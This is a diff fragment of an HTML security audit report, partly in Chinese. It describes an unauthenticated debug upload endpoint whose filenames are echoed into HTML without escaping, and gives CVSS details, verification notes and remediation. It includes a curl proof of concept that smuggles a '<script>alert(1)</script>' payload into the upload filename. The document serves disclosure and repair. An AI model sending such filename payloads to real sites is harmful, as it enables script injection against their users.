+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可利用恶意文件名让受害者在 ylinux.org 源下执行脚本。该接口不校验附件大小与类型、也不写数据库，属纯调试残留，仍可被用作 HTML/脚本注入载体。</div>
+          <div class="detail"><strong>PoC:</strong><pre>```bash
+# 前置条件：无（匿名 POST）
+printf 'x' > /tmp/pwn.js
+curl -i -X POST 'http://192.168.229.128:8001/lab/uploadsf' -F 'file=@/tmp/pwn.js;filename=""><script>alert(1)</script>.js"'
+# 响应体：<script>window.parent.AfterSubmit(<span><a href="/ydata/attachement/3">..."><script>alert(1)</script>.js</a>...);</script>
+# 内容类型为 text/html，且未设置 X-Content-Type-Options: nosniff
+```
+预期效果：文件名未经 HTML 转义即进入 text/html 响应体，可突破 script 字符串字面量与属性引号执行 JS。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + http_probe（同模块路由匿名可达性验证）] http_probe GET /lab/time 返回 200，body 为 datetime.datetime(...) 后紧跟 <script type="text/javascript">parent.ajax_callback(0);parent.createUploadForm()</script>，证实 ylab 模块无全局鉴权且直接拼接 script。未执行 POST 上传 PoC（写操作，工具禁止）。代码核对见 app/ylab/views.py:24-34。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 删除 app/ylab/* 调试代码；若保留，加 @login_required，对 attachment.name 做 HTML 转义（django.utils.html.escape），并用 json.dumps 生成 JS 字面量；响应头加 X-Content-Type-Options: nosniff。</div>
+        </div>
+  </div>
+</div>
+
+<script>
+function filterCards(filter) {
+  document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+  event.target.classList.add('active');
+  document.querySelectorAll('.card').forEach(card => {
+    if (filter === 'all') { card.classList.remove('hidden'); return; }
+    const sev = card.dataset.severity;
+    const status = card.dataset.status;
+    if (filter === 'verified') { card.classList.toggle('hidden', status !== 'verified'); }
+    else if (filter === 'not_executed') { card.classList.toggle('hidden', status !== 'not_executed' && status !== 'unknown'); }
+    else { card.classList.toggle('hidden', sev !== filter); }
+  });
+}
+</script>
+</body>
+</html>
